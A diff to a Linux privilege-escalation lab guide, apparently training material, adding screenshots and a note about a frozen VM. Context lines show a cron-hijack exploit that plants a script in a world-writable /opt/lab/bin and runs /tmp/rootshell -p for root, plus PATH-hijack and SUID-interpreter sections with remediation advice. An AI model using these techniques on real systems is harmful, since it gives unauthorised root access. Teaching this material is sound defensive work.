@@ -1,3 +1,5 @@
+# VM FROZE ON V4 AND I COULD NOT SSH BACK IN, WILL RETRY LATER
+
 # Phase 0 foothold and enumeration
 A threat actor starts with what every attacker has after credential theft or phishing: an unprivileged shell. The first move is enumeration - mapping what is misconfigured, unusual, or writable. That is your Phase 0: find the seven deployed vectors before exploiting any of them.
 ## Connect and Confirm
@@ -197,6 +199,9 @@ ls -ld /opt/lab/bin
 * `ls -la /opt/lab/bin/agent` returning No such file or directory is the finding.
 * `ls -ld` shows the directory's own attributes `(-d)` rather than its contents; `drwxrwxrwx` means you can create files there.
 
+<img width="567" height="151" alt="image" src="https://github.com/user-attachments/assets/ef53b734-4404-48a0-a65a-55748e8b7c6d" />
+
+
 ## Exploitation
 ```
 cat > /opt/lab/bin/agent <<'EOF'
@@ -211,11 +216,9 @@ chmod +x /opt/lab/bin/agent
 /tmp/rootshell -p
 id
 ```
-
 ## Proof 
 Output of the agent script you created, `/tmp/rootshell -p`, `id`, and your hostname.<br>
-[SCREENSHOT]
-
+<img width="685" height="287" alt="image" src="https://github.com/user-attachments/assets/49aad287-1299-4af1-975a-13c73296045c" />
 ## Remediation
 Every binary referenced by cron must live in a root-only-writable directory. Monitor for schedule entries that reference missing files.
 
@@ -233,6 +236,8 @@ ls -ld /opt/lab/bin
 * `cat /etc/profile.d/lab-path.sh` - files in `/etc/profile.d/` run at every login, so their contents define the shared environment.
 * `echo $PATH` - shows the search order for your shell: `/opt/lab/bin` first, then the standard directories.
 * `ls -ld /opt/lab/bin` - confirms you can create files in that first-searched directory.
+
+<img width="868" height="157" alt="image" src="https://github.com/user-attachments/assets/6bb6d144-3158-42ea-9ea3-d700d785d292" />
 
 ## Exploitation
 ```
@@ -342,8 +347,6 @@ One-liner, the id output (uid=0), and your hostname.
 
 ## Remediation
 Never set SUID on scripting interpreters; remove it with `chmod u-s /opt/lab/bin/python3`. Treat any SUID binary outside `/usr/bin`, `/usr/sbin`, `/bin`, `/sbin` with suspicion.
-
-
 
 # Exploitation Summary 
 | # | Vector | Discovery shortcut | Exploitation in one line | Wait |
